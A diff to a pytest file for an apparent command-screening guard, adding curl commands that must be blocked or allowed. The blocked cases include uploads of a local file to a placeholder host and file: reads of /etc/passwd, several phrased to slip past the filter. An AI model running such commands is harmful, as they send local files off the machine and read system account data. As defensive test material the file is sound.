@@ -794,6 +794,16 @@ def test_force_pushes_still_stop_in_damage_control(cmd):
     "curl --proto-default file /etc/passwd",
     "curl --proto-d=file /etc/passwd",
     "ls -lT; curl -T notes.txt https://x",
+    "curl 'https://x/?a=1&' -sT notes.txt",               # a quoted & ends nothing
+    "curl -H 'X-A;' -sT notes.txt https://x",
+    "curl file:/etc/passwd#curl",                         # no second curl
+    "curl -sTdir/mycurl https://x",
+    "sudo curl -sT notes.txt https://x",
+    "env A=1 curl --upl notes.txt https://x",
+    "curl -s --expand-upload-file notes.txt https://x",   # curl 8.3+: the same option, expanded
+    "curl -s --expand-proto-default file notes.txt",
+    "curl -s --variable x=file:notes.txt --expand-url '{{x}}'",
+    "curl -s http://x/a -sT notes.txt",
 ])
 def test_curl_never_sends_a_local_file(cmd):
     assert verdict(cmd) == "block", cmd
@@ -823,6 +833,16 @@ def test_curl_without_a_file_upload_is_not_refused_for_it(cmd):
     "lsof -iTCP:3300 -sTCP:LISTEN; curl -s http://localhost:3300",   # another program's -T…
     "curl -s 'http://[::1]:8080/a'",                      # an IPv6 host, not a glob in the scheme
     "curl --proto-default https example.com",
+    "curl -s -H 'Content-Type: application/json' -d '{\"a\":1}' https://x",   # a JSON body
+    "curl -s --json '{\"name\":\"x\"}' https://x",
+    "curl -s -X POST -d '[{\"a\":1}]' https://x",
+    "curl -s -A 'Mozilla/5.0 [en]:x' http://x",
+    "curl -s -w '%{http_code}:%{time_total}' https://x",
+    "curl -s '[::1]:8080/'",
+    "curl -s \"${HOST}:8080/health\"",
+    "curl -s -e 'file:/x' https://x",                      # a referer value, not a URL fetched
+    "curl -s http://x ;lsof -iTCP:3300",
+    "curl -s http://x\nlsof -iTCP:3300",
 ])
 def test_curl_without_an_upload_is_not_refused_as_one(cmd):
     """T1049: the -T/file: checks refuse only an upload or a file: URL."""
